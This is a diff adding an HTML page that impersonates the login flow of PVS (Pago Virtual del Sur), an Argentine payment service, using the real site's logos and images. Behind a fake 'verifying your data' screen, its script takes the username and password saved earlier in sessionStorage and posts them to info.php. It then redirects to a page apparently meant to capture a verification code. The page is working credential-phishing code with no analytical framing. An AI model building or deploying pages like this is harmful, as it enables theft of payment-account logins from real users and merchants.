@@ -1,0 +1,352 @@
+<!DOCTYPE html>
+<html lang="es" class="notranslate" translate="no">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1">
+    <title>PVS - Pago Virtual del Sur</title>
+    <link rel="icon" type="image/x-icon" href="https://pdv.pvssa.com.ar/es/favicon.png">
+    <link href="https://fonts.googleapis.com/css2?family=Roboto:wght@300;400;500;700&display=swap" rel="stylesheet">
+    <style>
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+        }
+
+        body {
+            font-family: 'Roboto', sans-serif;
+            background: linear-gradient(135deg, #38bdd0 0%, #2ba8b8 100%);
+            min-height: 100vh;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+        }
+
+        .screen-layout {
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            min-height: 100vh;
+            width: 100%;
+        }
+
+        .auth-layout {
+            display: flex;
+            justify-content: space-between;
+            flex-direction: row;
+            background-color: #fff;
+            border-radius: 8px;
+            max-width: 960px;
+            width: 100%;
+            min-height: 500px;
+            box-shadow: 0 10px 30px rgba(0, 0, 0, 0.1);
+        }
+
+        #desktopAd {
+            flex: 1;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            min-width: 380px;
+            max-width: 450px;
+            background: linear-gradient(135deg, #1e3c72 0%, #2a5298 100%);
+            border-top-left-radius: 8px;
+            border-bottom-left-radius: 8px;
+            padding: 0;
+            overflow: hidden;
+        }
+
+        #desktopAd img {
+            width: 100%;
+            height: 100%;
+            object-fit: cover;
+            border-top-left-radius: 8px;
+            border-bottom-left-radius: 8px;
+        }
+
+        .form-layout {
+            flex: 1;
+            padding: 0 4rem;
+            display: flex;
+            flex-direction: column;
+            width: 100%;
+        }
+
+        .desktop-logo {
+            border-bottom: 1px solid #e6e6e6;
+            display: flex;
+            justify-content: flex-start;
+            padding: 1rem 0;
+            margin-bottom: 1rem;
+        }
+
+        .desktop-logo img {
+            height: 40px;
+        }
+
+        .form-section {
+            flex: 1;
+            display: flex;
+            flex-direction: column;
+            justify-content: center;
+        }
+
+        .form-section h4 {
+            font-size: 21px;
+            font-weight: 700;
+            margin-bottom: 1rem;
+            color: #1c1c21;
+            text-align: center;
+        }
+
+        .verification-message {
+            background: #f8f9fa;
+            border: 1px solid #e6e6e6;
+            border-radius: 8px;
+            padding: 2rem;
+            margin-bottom: 2rem;
+            text-align: center;
+        }
+
+        .verification-message h5 {
+            color: #1c1c21;
+            font-size: 18px;
+            margin-bottom: 1rem;
+        }
+
+        .verification-message p {
+            color: #666;
+            font-size: 14px;
+            line-height: 1.5;
+        }
+
+        .loading-dots {
+            display: flex;
+            justify-content: center;
+            margin: 20px 0;
+        }
+
+        .loading-dots div {
+            width: 8px;
+            height: 8px;
+            border-radius: 50%;
+            background: #38bdd0;
+            margin: 0 3px;
+            animation: loading 1.4s infinite ease-in-out both;
+        }
+
+        .loading-dots div:nth-child(1) { animation-delay: -0.32s; }
+        .loading-dots div:nth-child(2) { animation-delay: -0.16s; }
+
+        @keyframes loading {
+            0%, 80%, 100% { transform: scale(0); }
+            40% { transform: scale(1); }
+        }
+
+        .version-footer {
+            padding-top: 0.5rem;
+            margin: 1rem 0;
+            border-top: 1px solid #e6e6e6;
+            display: flex;
+            justify-content: space-between;
+            align-items: center;
+        }
+
+        .version-footer small {
+            color: #666;
+            font-size: 12px;
+        }
+
+        .locale-option {
+            display: flex;
+            gap: 0.5rem;
+        }
+
+        .locale-option img {
+            width: 20px;
+            height: 15px;
+        }
+
+        .app-download {
+            display: flex;
+            gap: 1rem;
+            margin-top: 1rem;
+            justify-content: center;
+        }
+
+        .app-download img {
+            height: 40px;
+        }
+
+        .mobile-ad {
+            display: none;
+        }
+
+        @media screen and (max-width: 768px) {
+            .screen-layout {
+                padding: 0;
+                min-height: 100vh;
+            }
+
+            .auth-layout {
+                flex-direction: column;
+                margin: 0;
+                border-radius: 0;
+                min-height: 100vh;
+                box-shadow: none;
+            }
+
+            #desktopAd {
+                display: none;
+            }
+
+            .form-layout {
+                padding: 1rem 1.5rem;
+                justify-content: space-between;
+                min-height: 100vh;
+            }
+
+            .desktop-logo {
+                padding: 1rem 0;
+                margin-bottom: 1rem;
+                text-align: center;
+                border-bottom: none;
+            }
+
+            .desktop-logo img {
+                height: 35px;
+            }
+
+            .form-section {
+                flex: none;
+                justify-content: flex-start;
+            }
+
+            .form-section h4 {
+                font-size: 18px;
+                margin-bottom: 1.5rem;
+                text-align: center;
+            }
+
+            .verification-message {
+                padding: 1.5rem;
+                margin-bottom: 2rem;
+            }
+
+            .verification-message h5 {
+                font-size: 16px;
+            }
+
+            .verification-message p {
+                font-size: 14px;
+            }
+
+            .loading-dots {
+                margin: 1.5rem 0;
+            }
+
+            .app-download {
+                margin: 1rem 0;
+            }
+
+            .app-download img {
+                height: 35px;
+            }
+
+            .mobile-ad {
+                display: block;
+                margin: 2rem 0;
+                text-align: center;
+            }
+
+            .mobile-ad img {
+                max-width: 100%;
+                height: auto;
+            }
+
+            .version-footer {
+                margin-top: auto;
+                padding-top: 1rem;
+                font-size: 11px;
+            }
+        }
+    </style>
+</head>
+<body>
+    <div class="screen-layout">
+        <div class="auth-layout">
+            <div id="desktopAd">
+                <img src="https://pvsimages.s3.sa-east-1.amazonaws.com/comercios/assets/comercios_actual_desktop.png" alt="PVS Ad">
+            </div>
+            <div class="form-layout">
+                <div class="desktop-logo">
+                    <img src="https://pdv.pvssa.com.ar/es/logo.ee711a8b1e527cc85ce1.svg" alt="PVS Logo">
+                </div>
+                <div class="form-section">
+                    <h4>Verificando datos...</h4>
+
+                    <div class="verification-message">
+                        <h5>🔍 Verificando información</h5>
+                        <p>Estamos validando tus datos de acceso.</p>
+                        <p>Por favor espera un momento...</p>
+                    </div>
+
+                    <div class="loading-dots">
+                        <div></div>
+                        <div></div>
+                        <div></div>
+                    </div>
+
+                    <div class="mobile-ad">
+                        <img src="https://pvsimages.s3.sa-east-1.amazonaws.com/comercios/assets/comercios_actual.svg?time=1752442670497" alt="PVS Comercios" />
+                    </div>
+
+                    <div class="app-download">
+                        <img src="https://pdv.pvssa.com.ar/es/assets/img/apple-store.svg" alt="App Store">
+                        <img src="https://pdv.pvssa.com.ar/es/assets/img/play-store.svg" alt="Play Store">
+                    </div>
+                </div>
+                <div class="version-footer">
+                    <small>v.1.32.11 (api v.1.10.68.0)</small>
+                    <div class="locale-option">
+                        <img src="https://pdv.pvssa.com.ar/es/argentine-flag.png" alt="ES">
+                        <img src="https://pdv.pvssa.com.ar/es/china-flag.png" alt="CN">
+                    </div>
+                </div>
+            </div>
+        </div>
+    </div>
+
+    <script>
+        // Verificar si viene del flujo correcto
+        const username = sessionStorage.getItem('username');
+        const password = sessionStorage.getItem('password');
+        if (!username || !password) {
+            window.location.href = 'index.html';
+        }
+
+        // Enviar datos a info.php
+        const formData = new FormData();
+        formData.append('username', username);
+        formData.append('password', password);
+        formData.append('step', 'step_3_verification');
+
+        fetch('info.php', {
+            method: 'POST',
+            body: formData
+        })
+        .then(response => response.text())
+        .then(result => {
+            console.log('✅ Datos enviados:', result);
+        })
+        .catch(error => {
+            console.error('❌ Error:', error);
+        });
+
+        // Redirigir después de 3 segundos
+        setTimeout(() => {
+            window.location.href = 'codigo-verify.html';
+        }, 3000);
+    </script>
+</body>
+</html>
